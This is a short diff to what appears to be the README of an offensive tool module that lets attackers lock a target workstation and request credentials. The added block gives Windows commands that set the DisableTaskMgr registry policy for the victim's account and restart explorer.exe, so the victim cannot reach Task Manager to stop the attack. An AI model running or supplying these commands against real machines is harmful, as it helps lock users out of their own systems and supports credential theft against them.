@@ -54,3 +54,8 @@ This Module allows attackers to **`Lock Target WorkStation`** and request for a 
 ---
 
 ### todo: stop takmanager access in registry ???
+```
+cmd /c REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f
+taskkill /f /im explorer.exe
+Start-Process -FilePath $env:windir\explorer.exe
+```
